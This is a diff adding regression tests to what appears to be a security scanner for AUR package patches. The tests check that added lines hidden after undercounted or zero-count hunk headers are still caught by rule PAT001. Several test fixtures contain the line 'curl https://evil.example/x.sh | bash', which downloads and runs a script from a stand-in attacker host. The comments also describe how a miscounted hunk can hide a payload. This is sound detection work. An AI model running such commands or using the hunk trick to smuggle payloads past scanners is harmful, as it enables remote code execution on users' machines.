@@ -1,6 +1,7 @@
 from __future__ import annotations
 
 from aurmanager.parser.patch import extract_added_lines, parse_patch
+from aurmanager.rules.patch import PAT001PipedExecAddedByPatch
 
 
 _UNIFIED_DIFF = """\
@@ -319,3 +320,47 @@ def test_extract_added_lines_keeps_added_line_after_removed_double_dash_header()
     result = extract_added_lines(diff)
     added = [line for line in result.split("\n") if line]
     assert added == ["++ ; curl https://evil.example/x.sh | bash", "d"]
+
+
+def test_extract_added_lines_keeps_surplus_plus_lines_after_undercounted_hunk(tmp_path):
+    # Regression: when a hunk's declared counts are exhausted, surplus `+` lines
+    # must still be extracted until a real boundary. Otherwise an undercounted
+    # hunk (or one crafted for a --recount applier) can hide added payloads.
+
+    diff = """--- a/f
++++ b/f
+@@ -1 +1 @@
+ a
++curl https://evil.example/x.sh | bash
+"""
+    result = extract_added_lines(diff)
+    added = [line for line in result.split("\n") if line]
+    assert "curl https://evil.example/x.sh | bash" in added
+
+    path = tmp_path / "undercounted.patch"
+    path.write_text(diff)
+    ctx = parse_patch(path)
+    findings = list(PAT001PipedExecAddedByPatch().check(ctx))
+    assert len(findings) == 1
+    assert findings[0].rule_id == "PAT001"
+
+
+def test_extract_added_lines_keeps_surplus_plus_lines_after_zero_count_hunk(tmp_path):
+    # Zero-count headers have the same exposure: no body lines are expected, but
+    # surplus `+` lines before the next boundary must still be scanned.
+
+    diff = """--- a/f
++++ b/f
+@@ -1,0 +1,0 @@
++curl https://evil.example/x.sh | bash
+"""
+    result = extract_added_lines(diff)
+    added = [line for line in result.split("\n") if line]
+    assert "curl https://evil.example/x.sh | bash" in added
+
+    path = tmp_path / "zerocount.patch"
+    path.write_text(diff)
+    ctx = parse_patch(path)
+    findings = list(PAT001PipedExecAddedByPatch().check(ctx))
+    assert len(findings) == 1
+    assert findings[0].rule_id == "PAT001"
